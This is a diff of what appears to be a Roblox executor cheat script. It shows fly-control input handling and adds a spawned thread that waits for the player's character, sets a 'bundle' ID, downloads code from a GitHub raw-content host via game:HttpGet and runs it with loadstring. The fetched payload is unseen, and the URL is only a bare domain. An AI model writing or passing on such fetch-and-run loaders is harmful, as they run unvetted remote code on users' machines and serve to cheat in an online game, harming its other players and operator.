@@ -782,10 +782,19 @@ if input.KeyCode == Enum.KeyCode.Space and vertDir == 1 then vertDir = 0
 elseif input.KeyCode == Enum.KeyCode.LeftControl and vertDir == -1 then vertDir = 0
 end
 end)
--- ЗАПУСК BUNDLE В ИЗОЛИРОВАННОМ ПОТОКЕ
+-- ЗАПУСК BUNDLE В ИЗОЛИРОВАННОМ ПОТОКЕ (С ПОЛНОЙ ССЫЛКОЙ И ОЖИДАНИЕМ ПЕРСОНАЖА)
 task.spawn(function()
-pcall(function()
-getgenv().bundle = "228580670335312"
-loadstring(game:HttpGet("githubusercontent.com"))()
-end)
+	local char = LP.Character or LP.CharacterAdded:Wait()
+	char:WaitForChild("Humanoid", 10)
+	task.wait(0.5)
+
+	getgenv().bundle = "228580670335312"
+	local ok, err = pcall(function()
+		local code = game:HttpGet("https://githubusercontent.com")
+		local fn = loadstring(code)
+		if fn then fn() end
+	end)
+	if not ok then
+		warn("[BUNDLE ERROR]:", err)
+	end
 end)
